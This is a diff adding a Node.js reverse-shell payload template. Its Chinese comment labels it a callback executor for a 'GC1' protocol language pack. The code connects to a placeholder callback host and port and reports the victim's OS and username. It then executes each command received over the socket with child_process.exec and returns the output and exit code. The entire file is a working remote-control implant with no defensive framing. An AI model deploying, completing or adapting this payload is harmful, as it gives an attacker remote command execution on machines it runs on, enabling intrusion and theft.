@@ -1,0 +1,42 @@
+// 反弹执行件（GC1 协议——gouchen 语言包；占位符渲染后使用）
+const net = require("net");
+const cp = require("child_process");
+const os = require("os");
+
+const gcHost = "{callback_host}";
+const gcPort = parseInt("{callback_port}", 10);
+const gcToken = "{token}";
+const gcIdent =
+  os.type() + " " + os.release() + "@" + (os.userInfo().username || "-");
+
+const gcSock = net.connect(gcPort, gcHost);
+gcSock.on("connect", () => {
+  gcSock.write("GC1 " + gcToken + " " + gcIdent + "\n");
+});
+let gcBuf = Buffer.alloc(0);
+gcSock.on("data", (chunk) => {
+  gcBuf = Buffer.concat([gcBuf, chunk]);
+  for (;;) {
+    const at = gcBuf.indexOf(10);
+    if (at < 0) break;
+    const gcCmd = gcBuf.slice(0, at).toString("utf8").replace(/\r$/, "").trim();
+    gcBuf = gcBuf.slice(at + 1);
+    if (!gcCmd) continue;
+    cp.exec(
+      gcCmd,
+      { timeout: 120000, maxBuffer: 1048576 },
+      (err, stdout, stderr) => {
+        let gcOut = stdout || Buffer.alloc(0);
+        if (stderr && stderr.length) {
+          gcOut = Buffer.concat([gcOut, Buffer.from(String(stderr))]);
+        }
+        if (gcOut.length > 65536) gcOut = gcOut.slice(0, 65536);
+        const gcRc = err && typeof err.code === "number" ? err.code : 0;
+        gcSock.write("GC2 " + gcRc + " " + gcOut.length + "\n");
+        gcSock.write(gcOut);
+      }
+    );
+  }
+});
+gcSock.on("close", () => process.exit(0));
+gcSock.on("error", () => process.exit(1));
